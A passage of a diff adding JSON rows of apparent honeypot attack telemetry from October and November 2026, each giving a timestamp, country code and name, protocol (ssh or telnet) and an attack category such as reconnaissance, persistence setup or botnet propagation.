+   "2026-10-10 17:48",
+   "",
+   "Unknown",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-10 19:05",
+   "",
+   "Unknown",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-10 20:42",
+   "410",
+   "South Korea",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-11 01:32",
+   "104",
+   "Myanmar",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-11 04:54",
+   "156",
+   "China",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-11 16:30",
+   "704",
+   "Vietnam",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-11 17:07",
+   "704",
+   "Vietnam",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-11 17:26",
+   "826",
+   "United Kingdom",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-10-11 22:00",
+   "704",
+   "Vietnam",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-12 02:08",
+   "704",
+   "Vietnam",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-12 02:16",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-12 03:36",
+   "704",
+   "Vietnam",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-12 09:07",
+   "704",
+   "Vietnam",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-12 11:27",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-12 12:11",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-12 12:26",
+   "704",
+   "Vietnam",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-12 19:22",
+   "704",
+   "Vietnam",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-12 20:14",
+   "704",
+   "Vietnam",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-12 20:41",
+   "410",
+   "South Korea",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-12 21:34",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-12 22:39",
+   "276",
+   "Germany",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-13 02:33",
+   "643",
+   "Russian Federation",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-13 03:05",
+   "356",
+   "India",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-13 03:37",
+   "356",
+   "India",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-13 13:49",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-13 14:17",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-13 16:40",
+   "484",
+   "Mexico",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-13 17:16",
+   "356",
+   "India",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-13 22:47",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-14 00:12",
+   "840",
+   "United States",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-10-14 00:14",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-14 05:00",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-14 05:14",
+   "356",
+   "India",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-14 09:26",
+   "156",
+   "China",
+   "ssh",
+   "Payload drop"
+  ],
+  [
+   "2026-10-15 02:33",
+   "840",
+   "United States",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-15 03:25",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-15 11:17",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-15 11:21",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-15 15:23",
+   "586",
+   "Pakistan",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-15 22:19",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-15 22:24",
+   "702",
+   "Singapore",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-16 02:17",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-16 05:07",
+   "032",
+   "Argentina",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-16 13:15",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-16 14:46",
+   "068",
+   "Bolivia",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-16 20:00",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-16 20:33",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-16 21:02",
+   "840",
+   "United States",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-16 22:46",
+   "840",
+   "United States",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-17 04:45",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-17 07:08",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-17 07:31",
+   "344",
+   "Hong Kong",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-17 11:08",
+   "840",
+   "United States",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-17 17:36",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-17 19:24",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-17 20:58",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-17 21:27",
+   "360",
+   "Indonesia",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-17 21:32",
+   "276",
+   "Germany",
+   "telnet",
+   "Payload drop"
+  ],
+  [
+   "2026-10-18 00:02",
+   "276",
+   "Germany",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-10-18 01:28",
+   "364",
+   "Iran",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-18 02:19",
+   "360",
+   "Indonesia",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-18 06:06",
+   "",
+   "Unknown",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-18 07:07",
+   "702",
+   "Singapore",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-18 11:00",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-18 11:43",
+   "170",
+   "Colombia",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-18 12:26",
+   "826",
+   "United Kingdom",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-18 16:33",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-19 08:31",
+   "360",
+   "Indonesia",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-19 08:34",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-19 10:11",
+   "704",
+   "Vietnam",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-19 14:23",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-19 14:35",
+   "840",
+   "United States",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-10-19 18:11",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-19 21:05",
+   "410",
+   "South Korea",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-10-19 23:59",
+   "380",
+   "Italy",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-20 00:00",
+   "380",
+   "Italy",
+   "?",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-20 00:11",
+   "392",
+   "Japan",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-10-20 05:29",
+   "410",
+   "South Korea",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-20 11:14",
+   "840",
+   "United States",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-10-20 16:00",
+   "152",
+   "Chile",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-20 18:04",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-20 19:13",
+   "410",
+   "South Korea",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-10-20 19:17",
+   "364",
+   "Iran",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-21 05:17",
+   "646",
+   "Rwanda",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-21 16:08",
+   "702",
+   "Singapore",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-21 20:46",
+   "360",
+   "Indonesia",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-21 21:09",
+   "398",
+   "Kazakhstan",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-22 10:57",
+   "840",
+   "United States",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-22 15:24",
+   "840",
+   "United States",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-23 09:48",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-23 11:40",
+   "764",
+   "Thailand",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-24 01:08",
+   "360",
+   "Indonesia",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-10-24 02:08",
+   "586",
+   "Pakistan",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-24 03:23",
+   "504",
+   "Morocco",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-24 05:19",
+   "600",
+   "Paraguay",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-24 17:02",
+   "360",
+   "Indonesia",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-25 00:00",
+   "276",
+   "Germany",
+   "?",
+   "Payload drop"
+  ],
+  [
+   "2026-10-25 02:27",
+   "276",
+   "Germany",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-25 04:27",
+   "156",
+   "China",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-25 09:57",
+   "032",
+   "Argentina",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-25 10:20",
+   "032",
+   "Argentina",
+   "ssh",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-25 12:12",
+   "804",
+   "Ukraine",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-25 15:39",
+   "860",
+   "Uzbekistan",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-25 16:58",
+   "752",
+   "Sweden",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-25 20:18",
+   "356",
+   "India",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-26 02:13",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-26 03:30",
+   "484",
+   "Mexico",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-26 04:32",
+   "410",
+   "South Korea",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-10-26 07:55",
+   "356",
+   "India",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-26 08:47",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-26 10:53",
+   "643",
+   "Russian Federation",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-26 13:23",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-26 17:30",
+   "344",
+   "Hong Kong",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-26 20:30",
+   "250",
+   "France",
+   "ssh",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-26 20:31",
+   "840",
+   "United States",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-26 20:39",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-27 01:15",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-27 04:06",
+   "702",
+   "Singapore",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-27 04:39",
+   "356",
+   "India",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-27 08:35",
+   "",
+   "Unknown",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-27 11:22",
+   "156",
+   "China",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-27 12:38",
+   "356",
+   "India",
+   "ssh",
+   "Defense evasion"
+  ],
+  [
+   "2026-10-27 13:27",
+   "764",
+   "Thailand",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-27 14:12",
+   "076",
+   "Brazil",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-28 02:49",
+   "826",
+   "United Kingdom",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-28 13:56",
+   "076",
+   "Brazil",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-28 16:17",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-28 19:14",
+   "344",
+   "Hong Kong",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-28 21:25",
+   "410",
+   "South Korea",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-28 22:37",
+   "404",
+   "Kenya",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-28 22:37",
+   "170",
+   "Colombia",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-29 04:21",
+   "704",
+   "Vietnam",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-29 07:49",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-29 11:12",
+   "704",
+   "Vietnam",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-29 11:28",
+   "764",
+   "Thailand",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-29 13:48",
+   "804",
+   "Ukraine",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-29 18:06",
+   "410",
+   "South Korea",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-30 03:55",
+   "840",
+   "United States",
+   "ssh",
+   "Payload drop"
+  ],
+  [
+   "2026-10-30 03:55",
+   "276",
+   "Germany",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-30 08:37",
+   "826",
+   "United Kingdom",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-30 08:41",
+   "840",
+   "United States",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-30 11:31",
+   "840",
+   "United States",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-10-30 11:31",
+   "840",
+   "United States",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-10-30 15:06",
+   "356",
+   "India",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-30 15:07",
+   "410",
+   "South Korea",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-30 15:34",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-30 19:56",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-31 04:30",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-31 05:16",
+   "840",
+   "United States",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-31 06:46",
+   "068",
+   "Bolivia",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-31 06:46",
+   "344",
+   "Hong Kong",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-31 06:47",
+   "840",
+   "United States",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-01 07:14",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-01 09:36",
+   "076",
+   "Brazil",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-01 19:14",
+   "704",
+   "Vietnam",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-01 19:30",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-01 21:41",
+   "458",
+   "Malaysia",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-01 23:56",
+   "100",
+   "Bulgaria",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-02 08:48",
+   "504",
+   "Morocco",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-02 12:58",
+   "410",
+   "South Korea",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-02 13:01",
+   "643",
+   "Russian Federation",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-03 09:46",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-03 10:31",
+   "690",
+   "Seychelles",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-03 12:27",
+   "826",
+   "United Kingdom",
+   "ssh",
+   "Payload drop"
+  ],
+  [
+   "2026-11-03 20:19",
+   "410",
+   "South Korea",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-11-03 21:21",
+   "840",
+   "United States",
+   "ssh",
+   "Payload drop"
+  ],
+  [
+   "2026-11-04 02:11",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-04 14:01",
+   "840",
+   "United States",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-04 22:39",
+   "410",
+   "South Korea",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-05 03:31",
+   "704",
+   "Vietnam",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-05 09:45",
+   "484",
+   "Mexico",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-05 14:26",
+   "752",
+   "Sweden",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-05 20:44",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-05 22:43",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-05 22:44",
+   "591",
+   "Panama",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-06 00:27",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-06 02:27",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-06 03:11",
+   "591",
+   "Panama",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-06 03:51",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-06 04:16",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-06 06:41",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-06 07:15",
+   "591",
+   "Panama",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-06 07:40",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-06 08:00",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-06 08:23",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-06 09:02",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-06 09:23",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-06 09:50",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-06 13:58",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-06 14:50",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-06 14:52",
+   "076",
+   "Brazil",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-06 18:25",
+   "591",
+   "Panama",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-06 21:12",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-06 21:36",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-07 02:05",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-07 03:02",
+   "356",
+   "India",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-07 03:22",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-07 05:00",
+   "356",
+   "India",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-07 06:43",
+   "591",
+   "Panama",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-07 07:47",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-07 10:47",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-07 11:44",
+   "591",
+   "Panama",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-07 12:57",
+   "702",
+   "Singapore",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-07 14:09",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-07 14:40",
+   "410",
+   "South Korea",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-07 16:24",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-07 19:24",
+   "804",
+   "Ukraine",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-07 21:56",
+   "591",
+   "Panama",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-08 06:56",
+   "344",
+   "Hong Kong",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-08 22:13",
+   "643",
+   "Russian Federation",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-08 22:15",
+   "643",
+   "Russian Federation",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-09 07:37",
+   "528",
+   "Netherlands",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-11-10 05:37",
+   "528",
+   "Netherlands",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-10 11:28",
+   "826",
+   "United Kingdom",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-10 14:01",
+   "344",
+   "Hong Kong",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-11 00:19",
+   "702",
+   "Singapore",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-11 02:45",
+   "276",
+   "Germany",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-12 00:27",
+   "704",
+   "Vietnam",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-12 08:10",
+   "704",
+   "Vietnam",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-12 23:42",
+   "826",
+   "United Kingdom",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-13 10:25",
+   "276",
+   "Germany",
+   "telnet",
+   "Payload drop"
+  ],
+  [
+   "2026-11-13 11:35",
+   "276",
+   "Germany",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-11-13 11:49",
+   "643",
+   "Russian Federation",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-13 15:28",
+   "276",
+   "Germany",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-13 23:04",
+   "356",
+   "India",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-14 05:09",
+   "528",
+   "Netherlands",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-11-14 05:11",
+   "276",
+   "Germany",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-14 05:17",
+   "250",
+   "France",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-11-14 05:18",
+   "250",
+   "France",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-14 11:53",
+   "344",
+   "Hong Kong",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-14 18:27",
+   "356",
+   "India",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-14 19:36",
+   "344",
+   "Hong Kong",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-15 08:45",
+   "702",
+   "Singapore",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-11-15 16:26",
+   "276",
+   "Germany",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-16 01:23",
+   "643",
+   "Russian Federation",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-16 08:40",
+   "276",
+   "Germany",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-11-16 15:51",
+   "804",
+   "Ukraine",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-11-16 15:58",
+   "031",
+   "Azerbaijan",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-11-16 17:11",
+   "528",
+   "Netherlands",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-11-16 19:50",
+   "288",
+   "Ghana",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-16 21:06",
+   "840",
+   "United States",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-17 04:23",
+   "356",
+   "India",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-17 05:20",
+   "380",
+   "Italy",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-17 08:05",
+   "380",
+   "Italy",
+   "ssh",
+   "Payload drop"
+  ],
+  [
+   "2026-11-17 13:54",
+   "752",
+   "Sweden",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-17 21:22",
+   "704",
+   "Vietnam",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-11-18 07:34",
+   "643",
+   "Russian Federation",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-18 11:27",
+   "702",
+   "Singapore",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-18 12:11",
+   "702",
+   "Singapore",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-18 12:33",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-11-18 16:27",
+   "840",
+   "United States",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-11-18 18:26",
+   "356",
+   "India",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-18 19:03",
+   "380",
+   "Italy",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-11-18 21:07",
+   "410",
+   "South Korea",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
